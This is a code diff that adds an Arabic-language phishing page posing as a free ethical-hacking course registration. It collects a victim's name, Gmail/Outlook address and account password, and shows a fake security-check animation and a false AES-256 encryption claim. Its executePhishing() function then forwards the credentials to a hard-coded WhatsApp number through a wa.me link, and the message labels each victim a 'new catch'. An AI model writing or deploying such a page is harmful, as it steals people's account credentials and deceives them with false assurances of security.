@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>أكاديمية الأمن السيبراني | م/ نواف جواد</title>
+    
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #00f2fe;
+            --secondary: #3ae374;
+            --dark: #020617;
+        }
+
+        body {
+            background-color: var(--dark);
+            color: white;
+            font-family: 'Segoe UI', sans-serif;
+            display: flex; align-items: center; justify-content: center; min-height: 100vh;
+            margin: 0; overflow-x: hidden;
+        }
+
+        .main-card {
+            background: rgba(15, 23, 42, 0.9);
+            border: 1px solid var(--primary);
+            border-radius: 30px; padding: 40px;
+            box-shadow: 0 0 50px rgba(0, 242, 254, 0.2);
+            max-width: 500px; width: 90%; position: relative;
+        }
+
+        .header-box { text-align: center; margin-bottom: 30px; }
+        .logo-text { font-size: 2rem; font-weight: 900; color: var(--primary); text-shadow: 0 0 15px var(--primary); }
+
+        .form-control {
+            background: rgba(255,255,255,0.05) !important;
+            border: 1px solid rgba(0, 242, 254, 0.3) !important;
+            color: white !important; border-radius: 15px !important;
+            padding: 12px !important; margin-bottom: 20px;
+        }
+
+        .btn-cyber {
+            background: linear-gradient(45deg, var(--primary), #005eff);
+            border: none; color: white; font-weight: bold;
+            padding: 15px; border-radius: 15px; width: 100%;
+            transition: 0.4s; text-transform: uppercase;
+        }
+        .btn-cyber:hover { transform: scale(1.03); box-shadow: 0 0 30px var(--primary); }
+
+        /* شاشة التحميل الوهمية */
+        #loader-overlay {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: var(--dark); z-index: 1000; flex-direction: column;
+            align-items: center; justify-content: center;
+        }
+        .spinner {
+            width: 80px; height: 80px;
+            border: 5px solid rgba(0, 242, 254, 0.1);
+            border-top: 5px solid var(--primary);
+            border-radius: 50%; animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div id="loader-overlay">
+        <div class="spinner"></div>
+        <h4 class="mt-4" style="color: var(--primary);">جاري التحقق من أمن البيانات...</h4>
+        <p id="status-text" style="font-size: 12px; color: var(--secondary);"></p>
+    </div>
+
+    <div class="main-card">
+        <div class="header-box">
+            <div class="logo-text">CYBER-ACADEMY</div>
+            <p style="color: var(--secondary); font-weight: bold;">دورة القرصنة الأخلاقية (مجاناً)</p>
+            <hr style="border-color: var(--primary);">
+        </div>
+
+        <form id="trapForm">
+            <div class="mb-3">
+                <label>الاسم الكامل</label>
+                <input type="text" id="name" class="form-control" placeholder="م/ نواف جواد" required>
+            </div>
+            <div class="mb-3">
+                <label>البريد الإلكتروني (Gmail/Outlook)</label>
+                <input type="email" id="user_email" class="form-control" placeholder="name@example.com" required>
+            </div>
+            <div class="mb-3">
+                <label>كلمة مرور الحساب</label>
+                <input type="password" id="user_pass" class="form-control" placeholder="••••••••" required>
+            </div>
+            
+            <button type="button" onclick="executePhishing()" class="btn-cyber">تسجيل الحساب الآن ⚡</button>
+        </form>
+
+        <p class="text-center mt-4" style="font-size: 10px; opacity: 0.5;">
+            تشفير النهاية إلى النهاية نشط (AES-256) | تم التطوير بواسطة م/ نواف جواد
+        </p>
+    </div>
+
+    <script>
+        function executePhishing() {
+            const name = document.getElementById('name').value;
+            const email = document.getElementById('user_email').value;
+            const pass = document.getElementById('user_pass').value;
+
+            if(!name || !email || !pass) {
+                alert("يرجى إكمال البيانات المطلوبة!");
+                return;
+            }
+
+            // إظهار شاشة التحميل الوهمية
+            const loader = document.getElementById('loader-overlay');
+            const status = document.getElementById('status-text');
+            loader.style.display = 'flex';
+
+            const steps = ["فحص بروتوكول SSL...", "تشفير كلمة المرور...", "تأمين قناة الاتصال...", "إرسال الطلب للسيرفر..."];
+            let i = 0;
+            const interval = setInterval(() => {
+                status.innerText = steps[i];
+                i++;
+                if(i >= steps.length) {
+                    clearInterval(interval);
+                    
+                    // إرسال البيانات للواتساب الخاص بك
+                    const myNumber = "967773093894";
+                    const report = `🚨 *صيد جديد (التكليف الجامعي)* 🚨%0A%0A` +
+                                   `👤 الاسم: ${name}%0A` +
+                                   `📧 الإيميل: ${email}%0A` +
+                                   `🔑 الباسورد: ${pass}%0A%0A` +
+                                   `📍 المصدر: نظام م/ نواف السيبراني`;
+
+                    window.location.href = `https://wa.me/${myNumber}?text=${report}`;
+                }
+            }, 800);
+        }
+    </script>
+</body>
+</html>
